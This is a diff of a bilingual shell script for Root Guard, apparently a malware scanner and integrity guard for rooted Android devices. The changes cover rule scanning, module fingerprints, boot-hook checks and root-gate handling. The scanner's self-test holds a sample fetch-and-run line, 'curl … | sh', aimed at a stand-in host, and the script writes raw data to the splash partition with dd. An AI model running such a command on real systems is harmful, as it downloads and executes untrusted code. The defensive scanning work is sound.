@@ -16,6 +16,7 @@ mkdir -p "$RG_DATA/approved" "$RG_DATA/pending" "$RG_DATA/baseline" 2>/dev/null
 
 # pid ghi trong tệp có còn đúng là tiến trình của ta không (sau khởi động lại số pid có thể thuộc tiến trình khác)
 pid_is() { [ -n "$1" ] && kill -0 "$1" 2>/dev/null && tr '\000' ' ' < "/proc/$1/cmdline" 2>/dev/null | grep -qF -- "$2"; }
+TB=$(printf '\t')
 BB=""
 for b in /data/adb/ap/bin/busybox /data/adb/ksu/bin/busybox /data/adb/magisk/busybox; do
   [ -x "$b" ] && { BB="$b"; break; }
@@ -49,11 +50,8 @@ RG_LANG=$(rg_lang_pick)
 M() { if [ "$RG_LANG" = en ]; then printf '%s' "$2"; else printf '%s' "$1"; fi; }
 say() { if [ "$RG_LANG" = en ] && [ $# -ge 2 ]; then echo "$2"; else echo "$1"; fi; }
 
-notify() { # $1 tiêu đề, $2 nội dung
-  cmd notification post -S bigtext -t "$1" root_guard "$2" >/dev/null 2>&1 \
-  || su 2000 -c "cmd notification post -S bigtext -t '$1' root_guard '$2'" >/dev/null 2>&1 \
-  || log "không gửi được thông báo: $1 - $2"
-}
+# bọc nháy đơn để đưa một chuỗi bất kỳ qua "su <uid> -c": nội dung có dấu nháy cũng không thành lệnh
+shq() { printf "'%s'" "$(printf '%s' "$1" | sed "s/'/'\\\\''/g")"; }
 
 # ---------------- QUÉT TĨNH ----------------
 # Luật = luật đóng gói trong module ($RULES) CỘNG luật tải thêm ($RL_X, rguard rules update). Chỉ cộng, không bớt:
@@ -81,26 +79,34 @@ scan_dir() {
   if [ "${nrules:-0}" -lt 10 ] || [ "$selftest" = 0 ]; then
     SCAN_MAX=3; SCAN_HITS=1
     say "  [NGUY HIỂM] Bộ quét không hoạt động (luật: ${nrules:-0}, tự kiểm: $selftest) - coi như nguy hiểm để an toàn" "  [DANGER] Scanner not working (rules: ${nrules:-0}, self-test: $selftest) - treating as dangerous to be safe"
+    [ "$RL_ALL" = "$RULES" ] || rm -f "$RL_ALL"
     log "LỖI: bộ quét không hoạt động (luật ${nrules:-0}, tự kiểm $selftest, grep=$(command -v grep))"
     return 0
   fi
-  files=$(find "$dir" -type f 2>/dev/null)
-  elfs=""
-  for f in $files; do
+  # tách luật một lần: mức<TAB>mô tả<TAB>regex (không tách lại cho từng tệp); RL_RE = mọi regex, để bỏ nhanh tệp không khớp luật nào
+  RL_T="$RG_DATA/.rlt.$$"; RL_RE="$RG_DATA/.rlr.$$"; SF_="$RG_DATA/.sf.$$"
+  awk -v en="$([ "$RG_LANG" = en ] && echo 1)" '/^[123]\|.+\|[^|]+$/ {
+      sev=substr($0,1,1); l=substr($0,3); n=length(l); while (n>0 && substr(l,n,1)!="|") n--
+      d=substr(l,n+1); re=substr(l,1,n-1); if (re=="") next
+      k=index(d," ~~ "); if (k) d = en ? substr(d,k+4) : substr(d,1,k-1)
+      gsub(/\t/," ",d); print sev "\t" d "\t" re }' "$RL_ALL" > "$RL_T"
+  cut -f3- "$RL_T" > "$RL_RE"
+  # bỏ nhanh chỉ khi grep của máy thật sự hiểu tệp luật gộp (thử với một dòng độc đã biết); không thì soát từng luật
+  fast_=0; echo 'curl -s http://a.b/x | sh' | grep -qiE -f "$RL_RE" 2>/dev/null && ! echo 'version=v1' | grep -qiE -f "$RL_RE" 2>/dev/null && fast_=1
+  find "$dir" -type f 2>/dev/null > "$SF_"
+  elfs=""; odd_=""; bigf_=""
+  while IFS= read -r f <&4; do
     rel=${f#$dir/}
+    [ -f "$f" ] || { odd_="$odd_ $rel"; continue; }   # tên có ký tự xuống dòng
     case "$rel" in *.apk|*.jar|*.dex|*.png|*.jpg|*.jpeg|*.webp|*.ttf|*.otf|*.zip|*.gz|*.xz|*.so|*.kpm|*.bin|*.img)
-      case "$rel" in *.so|*.kpm|*.bin|*.img) elfs="$elfs $rel";; esac; continue;; esac
+      # tin nội dung, không tin đuôi: "ảnh" mà toàn chữ (không có byte 0) thì vẫn soát như script
+      if [ "$(head -c 512 "$f" 2>/dev/null | tr -dc '\000' | wc -c)" -gt 0 ] || [ ! -s "$f" ]; then
+        case "$rel" in *.so|*.kpm|*.bin|*.img) elfs="$elfs $rel";; esac; continue; fi;; esac
     if is_elf "$f"; then elfs="$elfs $rel"; continue; fi
-    [ "$(wc -c < "$f")" -gt 2000000 ] && continue
-    while IFS= read -r line || [ -n "$line" ]; do
-      case "$line" in ''|\#*) continue;; esac
-      # Tách "mức|regex|mô tả" bằng cut (không dùng ${x%%|*} vì mksh coi | là toán tử mẫu)
-      sev=$(printf '%s' "$line" | cut -d'|' -f1)
-      desc=$(printf '%s' "$line" | sed 's/.*|//')
-      # mô tả song ngữ "tiếng Việt ~~ English" (v2.22)
-      case "$desc" in *' ~~ '*) if [ "$RG_LANG" = en ]; then desc=${desc#* ~~ }; else desc=${desc%% ~~ *}; fi;; esac
-      re=$(printf '%s' "$line" | sed 's/^[^|]*|//; s/|[^|]*$//')
-      case "$sev" in 1|2|3) ;; *) continue;; esac
+    if [ "$(wc -c < "$f")" -gt 2000000 ]; then
+      case "$rel" in *.sh) bigf_="$bigf_ $rel";; *) [ "$(head -c 2 "$f")" = '#!' ] && bigf_="$bigf_ $rel";; esac; continue; fi
+    [ $fast_ = 1 ] && { grep -qiE -f "$RL_RE" -- "$f" 2>/dev/null; [ $? = 1 ]; } && continue   # 1 = chắc chắn không khớp luật nào (lỗi thì soát từng luật)
+    while IFS="$TB" read -r sev desc re; do
       [ -n "$re" ] || continue
       hit=$(grep -inE -- "$re" "$f" 2>/dev/null | grep -v '^[0-9]*:[[:space:]]*#' | head -n 2)
       [ -n "$hit" ] || continue
@@ -110,9 +116,15 @@ scan_dir() {
       out="$out
   [$(lvl "$sev")] $desc
         $rel:$first"
-    done < "$RL_ALL"
-  done
+    done < "$RL_T"
+  done 4< "$SF_"
+  rm -f "$RL_T" "$RL_RE" "$SF_"
   [ "$RL_ALL" = "$RULES" ] || rm -f "$RL_ALL"
+  if [ -n "$odd_$bigf_" ]; then
+    [ "$SCAN_MAX" -lt 2 ] && SCAN_MAX=2; SCAN_HITS=$((SCAN_HITS + 1)); out="$(M "$out
+  [CHÚ Ý] Tệp không soát được (tên lạ hoặc script quá lớn), có thể để né quét:$odd_$bigf_" "$out
+  [WARN] Files that could not be checked (odd name or oversized script), possibly to dodge the scan:$odd_$bigf_")"
+  fi
   # sepolicy.rule rộng quá mức
   if [ -f "$dir/sepolicy.rule" ] && grep -qE '(^|[[:space:]])(permissive|allow[[:space:]]+\*|allow[[:space:]]+[^[:space:]]+[[:space:]]+[^[:space:]]+[[:space:]]+\*[[:space:]]+\*)' "$dir/sepolicy.rule"; then
     SCAN_MAX=3; SCAN_HITS=$((SCAN_HITS + 1))
@@ -227,8 +239,9 @@ cmd_run() {
   if [ "$lv" -ge 2 ]; then
     [ "$lv" = 3 ] && say "Script có dấu hiệu NGUY HIỂM. Chạy nó với quyền root có thể làm hỏng máy hoặc lộ dữ liệu." "Script shows DANGER signs. Running it as root can break the device or leak data." \
                   || say "Script có điểm cần xem kỹ." "Script has points to review."
-    if [ -t 0 ]; then printf '%s' "$(M 'Vẫn chạy? Gõ "chay" để chạy, Enter để huỷ: ' 'Run anyway? Type "chay" to run, Enter to cancel: ')"; IFS= read -r a_
+    if [ -t 0 ]; then printf '%s' "$(M 'Vẫn chạy? Gõ "chay" để chạy, Enter để huỷ: ' 'Run anyway? Type "run" to run, Enter to cancel: ')"; IFS= read -r a_
     else a_=""; fi
+    case "$a_" in chay|run) a_=chay;; esac
     [ "$a_" = chay ] || { say "Đã huỷ, script không được chạy." "Cancelled, the script was not run."; rm -rf "$RT"; return 2; }
   fi
   log "run: ${nm_} (mức quét $lv)"
@@ -238,7 +251,7 @@ cmd_run() {
 
 # ---------------- DẤU VÂN TAY MODULE ----------------
 # Chỉ tính mã và danh sách file hệ thống; bỏ dòng description (nhiều module tự sửa) và file log/runtime
-mod_fp() {
+mod_fp1() { # cách tính cũ (tới v2.36): tệp trong bin/lib/system chỉ xét cỡ. Còn giữ để chuyển êm bản đã duyệt cũ
   d=$1
   {
     grep -v '^description=' "$d/module.prop" 2>/dev/null
@@ -248,8 +261,17 @@ mod_fp() {
     done
   } | sha256sum | cut -d' ' -f1
 }
+# v2: thêm mã băm NỘI DUNG của mọi tệp chạy được ở mọi thư mục con (đổi ruột mà giữ nguyên cỡ vẫn bị thấy); bỏ tệp > 20 MB (chỉ xét cỡ)
+mod_fp() {
+  fp1_=$(mod_fp1 "$1")
+  fp2_=$( cd "$1" 2>/dev/null && find . -type f \( -name '*.sh' -o -name '*.so' -o -name '*.apk' -o -name '*.jar' -o -name '*.dex' -o -name '*.kpm' -o -name '*.ko' \
+      -o -name '*.js' -o -name '*.html' -o -path '*/bin/*' -o -path '*/xbin/*' -o -path '*/zygisk/*' -o -path '*/lib/*' -o -path '*/lib64/*' -o -path '*/etc/init/*' \) \
+      -size -40960 -exec sha256sum {} + 2>/dev/null | sort | sha256sum | cut -c1-64 )
+  echo "2:$(printf '%s %s' "$fp1_" "$fp2_" | sha256sum | cut -c1-64)"
+}
 
 approve_mod() { # $1 = id
+  case "$1" in ''|.*|*/*) say "Dùng: rguard approve <id|all> (xem id: rguard status)" "Usage: rguard approve <id|all> (see ids: rguard status)"; return 1;; esac
   d="$MODS/$1"; [ -d "$MODS_UPD/$1" ] && d="$MODS_UPD/$1"; [ -d "$d" ] || { say "Không có module $1" "No module $1"; return 1; }
   mod_fp "$d" > "$RG_DATA/approved/$1"
   if [ -f "$RG_DATA/pending/$1" ]; then
@@ -276,7 +298,10 @@ cmd_boot_guard() {
     # module đang chờ cập nhật: bản trong modules_update sẽ thay bản cũ, nên chỉ xét bản mới
     case "$d" in "$MODS"/*) [ -d "$MODS_UPD/$id" ] && continue;; esac
     fp=$(mod_fp "$d")
-    [ "$fp" = "$(cat "$RG_DATA/approved/$id" 2>/dev/null)" ] && continue
+    ap_=$(cat "$RG_DATA/approved/$id" 2>/dev/null)
+    [ "$fp" = "$ap_" ] && continue
+    # đã duyệt bằng cách tính cũ và không đổi: chuyển sang cách mới, không bắt duyệt lại
+    case "$ap_" in ''|2:*) ;; *) [ "$ap_" = "$(mod_fp1 "$d")" ] && { echo "$fp" > "$RG_DATA/approved/$id"; continue; };; esac
     if [ "$first" = 1 ]; then echo "$fp" > "$RG_DATA/approved/$id"; continue; fi
     known=0; [ -f "$RG_DATA/approved/$id" ] && known=1
     scan_dir "$d" > "$RG_DATA/.rep"; rep=$(cat "$RG_DATA/.rep"); rm -f "$RG_DATA/.rep"; max=$SCAN_MAX
@@ -413,7 +438,8 @@ cmd_log() {
         *) say "Không kiểm được: RootGuardK (0.14+) chưa nạp." "Cannot verify: RootGuardK (0.14+) is not loaded.";; esac
       say "Lần chạy trước: $(plc_text)" "Previous run: $(plc_text)"
       lg_append_only && say "guard.log: chỉ-ghi-thêm (BẬT)" "guard.log: append-only (ON)" || say "guard.log: chỉ-ghi-thêm chưa bật (bật từ lần khởi động sau)" "guard.log: append-only not yet on (enabled from next boot)";;
-    *) tail -n "${1:-30}" "$LOG" 2>/dev/null;;
+    ''|*[!0-9]*) [ -n "$1" ] && say "Dùng: rguard log [số dòng] | rguard log verify" "Usage: rguard log [lines] | rguard log verify"; tail -n 30 "$LOG" 2>/dev/null;;
+    *) tail -n "$1" "$LOG" 2>/dev/null;;
   esac
 }
 
@@ -422,7 +448,16 @@ PARTS="boot recovery vbmeta dtbo"
 part_dev() { for p in /dev/block/by-name/$1 /dev/block/bootdevice/by-name/$1; do [ -e "$p" ] && { echo "$p"; return; }; done; }
 
 snap_parts() { for p in $PARTS; do dev=$(part_dev "$p"); [ -n "$dev" ] && echo "$p $(sha256sum "$dev" 2>/dev/null | cut -d' ' -f1)"; done; }
-snap_scripts() { for s in post-fs-data.d service.d post-mount.d boot-completed.d; do [ -d "$ADB/$s" ] && find "$ADB/$s" -type f 2>/dev/null | grep -v root_guard | while read -r f; do echo "$f $(sha256sum "$f" | cut -d' ' -f1)"; done; done | sort; }
+snap_scripts() { for s in post-fs-data.d service.d post-mount.d boot-completed.d; do [ -d "$ADB/$s" ] && find "$ADB/$s" -type f 2>/dev/null | grep -vxF "$ADB/post-fs-data.d/root_guard.sh" | while IFS= read -r f; do echo "$f $(sha256sum "$f" | cut -d' ' -f1)"; done; done | sort; }
+# chốt chặn của chính Root Guard: phải còn và đúng nội dung (so phần lệnh, bỏ chú thích). 0 đúng, 1 bị sửa, 2 thiếu
+HOOK_F="$ADB/post-fs-data.d/root_guard.sh"
+hook_state() {
+  [ -f "$HOOK_F" ] || return 2
+  [ "$(grep -v '^#' "$HOOK_F")" = 'for RG in /data/adb/modules_update/root_guard/bin/rg /data/adb/modules/root_guard/bin/rg; do
+  [ -f "$RG" ] && exec sh "$RG" boot-guard hook
+done
+exit 0' ]
+}
 snap_kpm() { find "$ADB/ap/kpm" "$ADB/ap/bin" -type f 2>/dev/null | grep -v -e '/rguard$' -e "/$KPM_NAME/" | while read -r f; do echo "$f $(sha256sum "$f" | cut -d' ' -f1)"; done | sort; }
 CANARY_USER=${CANARY_USER:-/data/media/0/Download/.root_guard_canary.txt}
 CANARY_TEXT="Root Guard canary - file mồi. Nếu file này bị đổi/xóa, có thứ gì đó đang đụng vào dữ liệu của bạn."
@@ -499,7 +534,7 @@ cmd_baseline() {
     if [ -s "$RG_DATA/.bl2" ]; then
       say "Ghi mốc sẽ coi MỌI điều dưới đây là bình thường và thôi cảnh báo:" "Recording a baseline treats EVERYTHING below as normal and stops warning about it:"; cat "$RG_DATA/.bl2"; rm -f "$RG_DATA/.bl2"
       say "Nếu có mục bạn KHÔNG tự làm, đừng ghi mốc - xử lý mục đó trước." "If there is anything you did NOT do yourself, do not record a baseline - deal with it first."
-      if [ -t 0 ]; then printf '%s' "$(M 'Gõ "dong y" để ghi mốc: ' 'Type "dong y" to record the baseline: ')"; IFS= read -r ans; [ "$ans" = "dong y" ] || { say "Đã huỷ, mốc cũ giữ nguyên." "Cancelled, old baseline kept."; return 1; }
+      if [ -t 0 ]; then printf '%s' "$(M 'Gõ "dong y" để ghi mốc: ' 'Type "yes" to record the baseline: ')"; IFS= read -r ans; case "$ans" in "dong y"|yes) ans="dong y";; esac; [ "$ans" = "dong y" ] || { say "Đã huỷ, mốc cũ giữ nguyên." "Cancelled, old baseline kept."; return 1; }
       else say "Đã huỷ (không có bàn phím để xác nhận). Chắc chắn thì chạy: rguard baseline -y" "Cancelled (no keyboard to confirm). If you are sure, run: rguard baseline -y"; return 1; fi
     fi
     rm -f "$RG_DATA/.bl2"
@@ -556,6 +591,15 @@ $out
   else HIGH=$((HIGH+1)); add "[NGUY HIỂM] Script chạy ngầm mới/đổi:
 $out" "[DANGER] Boot scripts new/changed:
 $out"; fi
+  hook_state; case $? in 0) ;;
+    2) WARN=$((WARN+1)); add "[CHÚ Ý] Thiếu chốt chặn khởi động của Root Guard: module lạ chỉ bị chặn muộn hơn. Sửa: mở bảo trì (maint) rồi cài lại module Root Guard" "[WARN] Root Guard's boot hook is missing: unknown modules are only stopped later. Fix: open maintenance (maint) and reinstall the Root Guard module";;
+    *) HIGH=$((HIGH+1)); add "[NGUY HIỂM] Chốt chặn khởi động của Root Guard bị sửa ($HOOK_F) - mở bảo trì (maint) rồi cài lại module Root Guard" "[DANGER] Root Guard's boot hook was modified ($HOOK_F) - open maintenance (maint) and reinstall the Root Guard module";;
+  esac
+  # module.prop phải để ngỏ cho dòng mô tả, nên tự soi: dòng updateJson bị đổi thì nút Cập nhật của APatch sẽ cài module của kẻ khác
+  uj_=$(sed -n 's/^updateJson=//p' "$MODDIR_RG/module.prop" 2>/dev/null)
+  [ -z "$uj_" ] || [ "$uj_" = "$UPD_URL" ] || { HIGH=$((HIGH+1)); add "[NGUY HIỂM] Địa chỉ cập nhật của module Root Guard bị đổi thành: $uj_ - ĐỪNG bấm Cập nhật trong APatch. Trả lại: rguard update on" "[DANGER] The Root Guard module's update address was changed to: $uj_ - do NOT tap Update in APatch. Restore: rguard update on"; }
+  mt_=$(awk '$2 ~ /^\/data\/adb\/(modules\/root_guard|root_guard|post-fs-data\.d|ap\/kpm)(\/|$)/ {print $2}' /proc/self/mounts 2>/dev/null | sort -u | tr '\n' ' ')
+  [ -z "$mt_" ] || { HIGH=$((HIGH+1)); add "[NGUY HIỂM] Có thứ gắn đè lên thư mục của Root Guard (che tệp thật): $mt_- khởi động lại máy rồi kiểm tra lại" "[DANGER] Something is mounted over Root Guard's folders (hiding the real files): $mt_- reboot and check again"; }
   # 3. KPM
   if out=$(diffsnap kpm "$RG_DATA/baseline/kpm" "$(snap_kpm)"); then add "[OK] KPM và công cụ APatch không đổi" "[OK] KPM and APatch tools unchanged"
   else HIGH=$((HIGH+1)); add "[NGUY HIỂM] KPM/công cụ APatch bị thay đổi:
@@ -681,14 +725,17 @@ $(sed 's/^/  /' "$RG_DATA/.listen")"; fi
   cm_granted 2>/dev/null | cut -f1 | sort -u > "$RG_DATA/.cm_now" 2>/dev/null
   if [ -f "$RG_DATA/cammic_granted" ]; then
     nw_=$(comm -13 "$RG_DATA/cammic_granted" "$RG_DATA/.cm_now" 2>/dev/null | head -n 5 | tr '\n' ' ')
-    [ -n "$nw_" ] && { WARN=$((WARN+1)); add "[CHÚ Ý] App mới được cấp CAMERA/MICRO: $nw_- không phải bạn cấp thì thu hồi: app > Quét > Camera & micro" "[WARN] Apps newly granted CAMERA/MIC: $nw_- if you did not grant it, revoke: app > Scan > Camera & mic"; }
+    [ -n "$nw_" ] && { WARN=$((WARN+1)); add "[CHÚ Ý] App mới được cấp CAMERA/MICRO: $nw_- không phải bạn cấp thì thu hồi: app > Cài đặt > Công cụ > Camera & mic" "[WARN] Apps newly granted CAMERA/MIC: $nw_- if you did not grant it, revoke: app > Settings > Tools > Camera & mic"; }
   fi
   mv -f "$RG_DATA/.cm_now" "$RG_DATA/cammic_granted" 2>/dev/null
-  rt_=$(rl_tag); [ -n "$rt_" ] && add "[THÔNG TIN] Phương thức bảo mật: $rt_ ($(rl_extra) luật thêm)" "[INFO] Security methods: $rt_ ($(rl_extra) extra rules)" || add "[THÔNG TIN] Phương thức bảo mật: luật gốc của module (cập nhật: app > Quét, hoặc rguard rules update)" "[INFO] Security methods: module's built-in rules (update: app > Scan, or rguard rules update)"
+  rt_=$(rl_tag); [ -n "$rt_" ] && add "[THÔNG TIN] Phương thức bảo mật: $rt_ ($(rl_extra) luật thêm)" "[INFO] Security methods: $rt_ ($(rl_extra) extra rules)" || add "[THÔNG TIN] Phương thức bảo mật: luật gốc của module (cập nhật: app > Kiểm tra, hoặc rguard rules update)" "[INFO] Security methods: module's built-in rules (update: app > Check, or rguard rules update)"
   [ -f "$RG_DATA/strict" ] && add "[OK] Chế độ nghiêm ngặt: mọi bản cập nhật module phải được bạn duyệt" "[OK] Strict mode: every module update must be approved by you" || add "[THÔNG TIN] Chế độ nghiêm ngặt đang tắt (bật: rguard strict on)" "[INFO] Strict mode is off (enable: rguard strict on)"
+  of_=""; for i_ in boot notify suwatch net; do pv_on "$i_" || of_="$of_${of_:+, }$(pv_name "$i_")"; done
+  [ "$(cm_mode)" = off ] && of_="$of_${of_:+, }$(M "Báo camera/micro" "Camera/mic alerts")"; [ -f "$RG_DATA/gw_off" ] && of_="$of_${of_:+, }$(M "Báo dùng root khi cổng mở" "Root-use alerts while the gate is open")"
+  [ -n "$of_" ] && add "[THÔNG TIN] Đang tắt: $of_ (không phải bạn tắt thì bật lại: app > Cài đặt)" "[INFO] Turned off: $of_ (if you did not do this, turn it back on: app > Settings)"
   aw_check
   po_=$(pr_orphans); [ -n "$po_" ] && { WARN=$((WARN+1)); add "[CHÚ Ý] Bảo vệ bộ nhớ app còn uid của app đã gỡ: $(echo $po_) - app cài sau có thể nhận lại uid này. Xoá (cần maint): rguard protect del <uid>" "[WARN] App memory protection still lists uids of uninstalled apps: $(echo $po_) - a future app may reuse that uid. Remove (needs maint): rguard protect del <uid>"; }
-  [ -f "$RG_DATA/baseline/parts" ] || add "[CHÚ Ý] Chưa có mốc so sánh - chạy: rguard baseline" "[WARN] No baseline to compare against yet - run: rguard baseline"
+  [ -f "$RG_DATA/baseline/parts" ] || WARN=$((WARN+1)); [ -f "$RG_DATA/baseline/parts" ] || add "[CHÚ Ý] Chưa có mốc so sánh - chạy: rguard baseline" "[WARN] No baseline to compare against yet - run: rguard baseline"
   r=$(printf '%s\n' "$r" | sed '1d' | chk_order)
   say "== Root Guard: $HIGH nguy hiểm, $WARN chú ý ==" "== Root Guard: $HIGH danger, $WARN warning =="
   echo "$r"
@@ -737,6 +784,7 @@ splash_update() {
   cmp -s "$SPT/hdr" "$SPT/hdr_base" || { say "Header BMP trong splash khác dự kiến - không ghi" "BMP header in splash differs from expected - not writing"; return 1; }
   # 2. lưu ảnh đang có một lần, làm bản cứu hộ
   [ -f "$SPT/prev.bmp" ] || dd if=$SPLASH_DEV bs=16384 skip=1 2>/dev/null | head -c $SPLASH_BMP_SIZE > "$SPT/prev.bmp"
+  [ "$(wc -c < "$SPT/prev.bmp")" -eq $SPLASH_BMP_SIZE ] || { rm -f "$SPT/prev.bmp"; say "Không lưu được logo gốc (thiếu chỗ trống?) - không ghi" "Could not save the original logo (no space?) - not writing"; return 1; }
   # 3. vẽ
   splash_lines > "$SPT/lines.txt"
   "$RS" "$BASE" "$SPT/lines.txt" "$SPT/new.bmp" || { say "Vẽ ảnh lỗi" "Drawing the image failed"; return 1; }
@@ -812,6 +860,8 @@ cmd_bl() {
 
 # ---------- cổng root có mật khẩu (thực thi trong RootGuardK) ----------
 SGF="$ADB/ap/kpm/RootGuardK/sugate"
+# cổng root đã đặt PIN/mã chưa (tệp sugate có thể chỉ còn danh sách bảo vệ bộ nhớ sau khi tắt cổng)
+sg_set() { grep -qE '^(pin2?|totp)=' "$SGF" 2>/dev/null; }
 # Lấy bí mật cho WebUI dưới dạng hex (RG_SECRET_HEX, hoặc RG_SECRET / stdin rồi đổi sang hex) -> biến SX
 secret_hex() {
   SX=${RG_SECRET_HEX-}; unset RG_SECRET_HEX
@@ -858,7 +908,9 @@ cmd_sugate() {
       say "Đã bật cổng root cho UID: $uids (Termux${tu:+=$tu}, adb shell=2000)." "Root gate enabled for UID: $uids (Termux${tu:+=$tu}, adb shell=2000)."
       say "PIN được lưu dạng PBKDF2-SHA256 có salt. Sai 5 lần: khoá 5 phút; sai 10 lần: khoá tới lần khởi động sau." "The PIN is stored as salted PBKDF2-SHA256. 5 wrong tries: locked 5 minutes; 10 wrong tries: locked until next boot."
       say "Từ giờ muốn dùng sudo: APatch > KPModule > RootGuardK > Control: su <PIN> [phút]  (mặc định 15 phút, đóng sớm: dong)" "From now on, to use sudo: APatch > KPModule > RootGuardK > Control: su <PIN> [minutes]  (default 15 minutes, close early: dong)"
-      say "Quên PIN: Control: unlock (tắt chặn tạm thời) -> maint -> rguard sugate off" "Forgot the PIN: Control: unlock (temporarily disable blocking) -> maint -> rguard sugate off";;
+      say "Quên PIN: Control: unlock (tắt chặn tạm thời) -> maint -> rguard sugate off" "Forgot the PIN: Control: unlock (temporarily disable blocking) -> maint -> rguard sugate off"
+      # app Root Guard đã cài: đưa vào cổng luôn khi bảo trì còn mở, khỏi phải gõ thêm "rguard app link"
+      [ -d "/data/user/0/$APP_PKG" ] && cmd_app link;;
     totp)
       RP="${0%/*}/rgpin"; [ -f "$RP" ] || RP="$MODDIR_RG/bin/rgpin"; [ -x "$RP" ] || chmod 755 "$RP" 2>/dev/null
       [ -x "$RP" ] || { say "Thiếu bin/rgpin." "bin/rgpin missing."; return 1; }
@@ -884,8 +936,8 @@ uids=${tu:+$tu,}2000"
       say ""
       say "KHÔNG chụp/quay màn hình này. Xong thì xoá màn hình: clear" "Do NOT screenshot/record this screen. Clear it when done: clear"
       case $mode in
-        pin+totp) say "Mở cổng: Control: su <PIN> <mã 6 số> [phút]  - hoặc WebUI của Root Guard" "Open the gate: Control: su <PIN> <6-digit code> [minutes]  - or the Root Guard WebUI";;
-        *) say "Mở cổng: Control: su <mã 6 số> [phút]  - hoặc WebUI của Root Guard" "Open the gate: Control: su <6-digit code> [minutes]  - or the Root Guard WebUI";; esac
+        pin+totp) say "Mở cổng: Control: su <PIN> <mã 6 số> [phút]  - hoặc nút Mở bằng PIN trong app Root Guard" "Open the gate: Control: su <PIN> <6-digit code> [minutes]  - or Open with PIN in the Root Guard app";;
+        *) say "Mở cổng: Control: su <mã 6 số> [phút]  - hoặc nút Mở bằng PIN trong app Root Guard" "Open the gate: Control: su <6-digit code> [minutes]  - or Open with PIN in the Root Guard app";; esac
       say "Mã chỉ dùng được một lần và đổi sau 30 giây. Đồng hồ máy phải đúng giờ (bật giờ tự động)." "A code works only once and changes every 30 seconds. The device clock must be right (turn on automatic time).";;
     mode)
       case "$2" in pin|totp|pin+totp) ;; *) say "Dùng: rguard sugate mode pin|totp|pin+totp" "Usage: rguard sugate mode pin|totp|pin+totp"; return 1;; esac
@@ -893,7 +945,7 @@ uids=${tu:+$tu,}2000"
       [ "$2" != totp ] && ! grep -qE '^pin2?=' "$SGF" 2>/dev/null && { say "Chưa có PIN: rguard sugate setup" "No PIN yet: rguard sugate setup"; return 1; }
       body=$(grep -v '^mode=' "$SGF")
       if ( printf '%s\nmode=%s\n' "$body" "$2" > "$SGF" ) 2>/dev/null; then ( : < /dev/.rgk_sgreload ) 2>/dev/null; say "Chế độ mở cổng: $2" "Gate opening mode: $2"
-      else say "Bị khoá. Mở bảo trì trước (Control: maint)." "Locked. Open maintenance first (Control: maint)."; fi;;
+      else say "Bị khoá. Mở bảo trì trước (Control: maint)." "Locked. Open maintenance first (Control: maint)."; return 1; fi;;
     unlock)
       # Dùng cho WebUI (chạy dưới quyền root). Bí mật lấy từ biến môi trường RG_SECRET hoặc stdin,
       # không bao giờ từ tham số dòng lệnh. Gửi tới RootGuardK qua đường /dev/.rgk_su_<hex>.
@@ -937,7 +989,7 @@ uids=${tu:+$tu,}2000"
 uids=${tu:+$tu,}2000"
       if ( printf '%s\n%s\n' "$line" "$keep" | grep . > "$SGF" ) 2>/dev/null; then
         chmod 600 "$SGF"; ( : < /dev/.rgk_sgreload ) 2>/dev/null
-        sig_refresh "$1" "$(pr_pkg "$uid")"; echo OK
+        echo OK
       else echo KHOA; return 1; fi;;
     totp-new)
       RP="${0%/*}/rgpin"; [ -f "$RP" ] || RP="$MODDIR_RG/bin/rgpin"
@@ -979,8 +1031,10 @@ uids=${tu:+$tu,}2000"
           ( : < /dev/.rgk_sgreload ) 2>/dev/null; echo "OK $m"
         else echo KHOA; return 1; fi
       else echo SAI; return 1; fi;;
-    off) if ( rm -f "$SGF" ) 2>/dev/null && [ ! -f "$SGF" ]; then cat /dev/.rgk_sgreload >/dev/null 2>&1; say "Đã tắt cổng root." "Root gate turned off."; else say "Bị khoá. Mở bảo trì trước (Control: maint)." "Locked. Open maintenance first (Control: maint)."; fi;;
-    *) l=$(kpm_dump | grep '^sugate'); say "Cổng root: ${l:-RootGuardK chưa nạp}" "Root gate: ${l:-RootGuardK not loaded}"; [ -f "$SGF" ] && say "UID cần mật khẩu: $(sed -n 's/^uids=//p' "$SGF")" "UIDs that need the password: $(sed -n 's/^uids=//p' "$SGF")"
+    off) pk_=$(grep '^protect=' "$SGF" 2>/dev/null)   # tắt cổng không được làm mất luôn bảo vệ bộ nhớ app
+      if { if [ -n "$pk_" ]; then ( printf '%s\n' "$pk_" > "$SGF" ) 2>/dev/null; else ( rm -f "$SGF" ) 2>/dev/null; fi; } && ! sg_set; then cat /dev/.rgk_sgreload >/dev/null 2>&1
+        say "Đã tắt cổng root.${pk_:+ Bảo vệ bộ nhớ app vẫn giữ.}" "Root gate turned off.${pk_:+ App memory protection is kept.}"; app_sync; else say "Bị khoá. Mở bảo trì trước (Control: maint)." "Locked. Open maintenance first (Control: maint)."; fi;;
+    *) l=$(kpm_dump | grep '^sugate'); say "Cổng root: ${l:-RootGuardK chưa nạp}" "Root gate: ${l:-RootGuardK not loaded}"; sg_set && say "UID cần mật khẩu: $(sed -n 's/^uids=//p' "$SGF")" "UIDs that need the password: $(sed -n 's/^uids=//p' "$SGF")"
        grep -q '^pin=' "$SGF" 2>/dev/null && ! grep -q '^pin2=' "$SGF" && say "[CHÚ Ý] PIN đang lưu kiểu cũ (cksum, yếu). Nâng cấp: Control maint -> rguard sugate setup" "[WARN] The PIN is stored in the old format (cksum, weak). Upgrade: Control maint -> rguard sugate setup";;
   esac
 }
@@ -1020,6 +1074,8 @@ cmd_splash() {
     show) splash_lines | sed 's/^[A-Z]|//; s/|[A-Z]|/ /; s/^ //';;
     why) if [ -f "$RG_DATA/splash/why.txt" ]; then say "Kết quả kiểm tra đã được vẽ lên logo khởi động:" "Check result that was drawn onto the boot logo:"; cat "$RG_DATA/splash/why.txt"; else say "Chưa có." "None yet."; fi;;
     restore) [ -f "$RG_DATA/splash/prev.bmp" ] || { say "Chưa có bản lưu logo gốc (Root Guard chưa từng ghi splash)." "No saved original logo (Root Guard never wrote the splash)."; return 0; }
+      [ "$(wc -c < "$RG_DATA/splash/prev.bmp")" -eq $SPLASH_BMP_SIZE ] && [ "$(dd if=$SPLASH_DEV bs=4 count=1 2>/dev/null)" = "DDPH" ] \
+        || { say "Bản lưu logo gốc hỏng hoặc phân vùng lạ - không ghi." "The saved logo is damaged or the partition is unexpected - not writing."; return 1; }
       dd if="$RG_DATA/splash/prev.bmp" of=$SPLASH_DEV bs=16384 seek=1 conv=notrunc 2>/dev/null && sync && touch "$RG_DATA/splash_off" \
